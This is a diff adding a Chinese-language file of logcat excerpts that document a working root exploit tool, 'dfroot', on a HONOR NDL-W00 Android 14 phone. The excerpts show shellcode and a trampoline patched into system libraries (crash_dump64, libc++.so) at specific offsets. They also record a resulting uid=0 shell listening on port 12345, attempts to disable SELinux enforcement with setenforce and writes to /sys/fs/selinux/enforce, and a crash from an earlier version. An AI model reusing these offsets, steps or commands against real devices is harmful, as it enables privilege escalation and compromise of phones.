@@ -1,0 +1,73 @@
+# 关键日志证据摘录（logcat，设备 12-26 本次开机抓取）
+
+## 1) v5 触发成功现场（run_v5_run.log，15:22:59 ~ 15:23:04）
+12-26 15:22:59.461  8642  8974 I dfroot  : app version: 1.19
+12-26 15:22:59.461  8642  8974 I dfroot  : manufacturer: HONOR
+12-26 15:22:59.461  8642  8974 I dfroot  : model: NDL-W00
+12-26 15:22:59.461  8642  8974 I dfroot  : android version: 14
+12-26 15:22:59.461  8642  8974 I dfroot  : security patch: 2024-12-01
+12-26 15:22:59.461  8642  8974 I dfroot  : kernel version: 5.15.149-android13-8-gc3acd08bd6a7
+12-26 15:22:59.893  8642  8974 I dfroot  : === setup ===
+12-26 15:22:59.894  8642  8974 I dfroot  : encap port: 35168
+12-26 15:22:59.894  8642  8974 I dfroot  : spi: 0x3687766b
+12-26 15:22:59.894  8642  8974 I dfroot  : 
+12-26 15:22:59.894  8642  8974 I dfroot  : === exploit (patching files) ===
+12-26 15:22:59.894  8642  8974 I dfroot  : patch: crash_dump64 <- splicehelper (1408 bytes)
+12-26 15:22:59.901  8642  8974 I dfroot  : patched 1408 bytes to /apex/com.android.runtime/bin/crash_dump64+0x0
+12-26 15:22:59.901  8642  8974 I dfroot  : Kernel 5.15 android13 -> Using KMI: android13-5.15
+12-26 15:23:00.842  8642  8974 I dfroot  : Finding symbol offsets for /system/lib64/libc++.so:
+12-26 15:23:00.842  8642  8974 I dfroot  : Found: hook=0x66d04 shellcode=0xacb20 len=464
+12-26 15:23:00.842  8642  8974 I dfroot  : patch: /system/lib64/libc++.so <- shellcode (464 bytes)
+12-26 15:23:00.844  8642  8974 I dfroot  : patched 464 bytes to /system/lib64/libc++.so+0xacb20
+12-26 15:23:00.844  8642  8974 I dfroot  : patch: /system/lib64/libc++.so <- trampoline (16 bytes)
+12-26 15:23:00.845  8642  8974 I dfroot  : patched 16 bytes to /system/lib64/libc++.so+0x66d00
+12-26 15:23:01.345  8642  8974 I dfroot  : 
+12-26 15:23:01.346  8642  8974 I dfroot  : === init  ===
+12-26 15:23:01.348  8642  8974 I dfroot  : Triggering hook...
+12-26 15:23:02.355  8642  8974 I dfroot  : libc++: loading custom module
+12-26 15:23:02.359 10832 10832 W sh      : type=1400 audit(0.0:3705): avc:  denied  { write } for  path="/dev/df" dev="tmpfs" ino=1629 scontext=u:r:shell:s0 tcontext=u:object_r:device:s0 tclass=file permissive=0
+12-26 15:23:02.359 10832 10832 W sh      : type=1400 audit(0.0:3706): avc:  denied  { write } for  path="/proc/10832/attr/exec" dev="proc" ino=127505 scontext=u:r:shell:s0 tcontext=u:r:init:s0 tclass=file permissive=0
+
+## 2) 监听就绪后主机 forward 验证（uid=0，域 u:r:shell:s0，SELinux Enforcing）
+uid=0(root) gid=0(root) groups=0(root),3009(readproc) context=u:r:shell:s0
+u:r:shell:s0
+Enforcing
+CapEff: 000001ffffffffff
+
+## 3) 设备侧 /proc/net/tcp6 监听行（0.0.0.0:12345 = 0000...:3039，st=0A，uid 0）
+00000000000000000000000000000000:3039 00000000000000000000000000000000:0000 0A ... uid=0 inode=120204
+
+## 4) SELinux 无法关闭的实测（root shell 内执行）
+getenforce -> Enforcing
+setenforce 0 2>&1 -> setenforce: Couldn't set enforcing status to '0': Invalid argument (rc=1)
+{ echo 0 > /sys/fs/selinux/enforce; } 2>&1 -> sh: can't create /sys/fs/selinux/enforce: Permission denied (rc=1)
+getprop ro.build.type -> user ; getprop ro.debuggable -> 0
+策略检索: 无任何 (allow ... (security (setenforce)))；仅 neverallow/dontaudit
+
+## 5) v4 修复 sentry 后无 panic 对照（run_v4.log，15:04:52 ~ 15:05:03）
+12-26 15:04:31.027 I/dfroot  (10482): version 1.19
+12-26 15:04:31.774 I/dfroot  (10482): recovery: HONOR NDL-W00, patch 2024-12-01: lockscreen=credential maintenance=off or unreadable | this firmware does not gate download mode
+12-26 15:04:32.980 W/DeviceIdleController( 2280): motion timeout went off and device isn't stationary
+12-26 15:04:33.352 I/AppFastHibernation( 2969): wakeup all fast H for timeout
+12-26 15:04:50.565 I/dfroot  (10482): app version: 1.19
+12-26 15:04:50.565 I/dfroot  (10482): manufacturer: HONOR
+12-26 15:04:50.565 I/dfroot  (10482): model: NDL-W00
+12-26 15:04:50.565 I/dfroot  (10482): android version: 14
+12-26 15:04:50.565 I/dfroot  (10482): security patch: 2024-12-01
+12-26 15:04:50.565 I/dfroot  (10482): kernel version: 5.15.149-android13-8-gc3acd08bd6a7
+12-26 15:04:50.684 W/libdfroot.so(10875): type=1400 audit(0.0:2804): avc:  denied  { search } for  name="tests" dev="dm-27" ino=142 scontext=u:r:untrusted_app:s0:c98,c256,c512,c768 tcontext=u:object_r
+12-26 15:04:50.684 W/libdfroot.so(10875): type=1400 audit(0.0:2805): avc:  denied  { search } for  name="tests" dev="dm-27" ino=142 scontext=u:r:untrusted_app:s0:c98,c256,c512,c768 tcontext=u:object_r
+
+## 6) 旧版（未修 sentry）panic 根因对照（run_v3.log，14:52:22 ~ 14:52:23）
+12-26 14:52:22.279 I/dfroot  (11440): patched 13504 bytes to /vendor/lib64/libbinderdebug.so+0x0
+12-26 14:52:22.281 I/dfroot  (11440): Finding symbol offsets for /system/lib64/libc++.so:
+12-26 14:52:22.283 I/dfroot  (11440): Found: hook=0x66d04 shellcode=0xacb20 len=464
+12-26 14:52:22.283 I/dfroot  (11440): patch: /system/lib64/libc++.so <- shellcode (464 bytes)
+12-26 14:52:22.286 I/dfroot  (11440): patched 464 bytes to /system/lib64/libc++.so+0xacb20
+12-26 14:52:22.286 I/dfroot  (11440): patch: /system/lib64/libc++.so <- trampoline (16 bytes)
+12-26 14:52:22.286 I/dfroot  (11440): patched 16 bytes to /system/lib64/libc++.so+0x66d00
+12-26 14:52:22.787 I/dfroot  (11440): 
+12-26 14:52:22.787 I/dfroot  (11440): === init  ===
+12-26 14:52:22.790 I/dfroot  (11440): Triggering hook...
+12-26 14:52:23.164 F/libc    ( 1195): Fatal signal 11 (SIGSEGV), code 1 (SEGV_MAPERR), fault addr 0x0 in tid 4482 (binder:1195_5), pid 1195 (binder:1195_3)
+12-26 14:52:23.190 I/dfroot  (11440): libc++: loading custom module
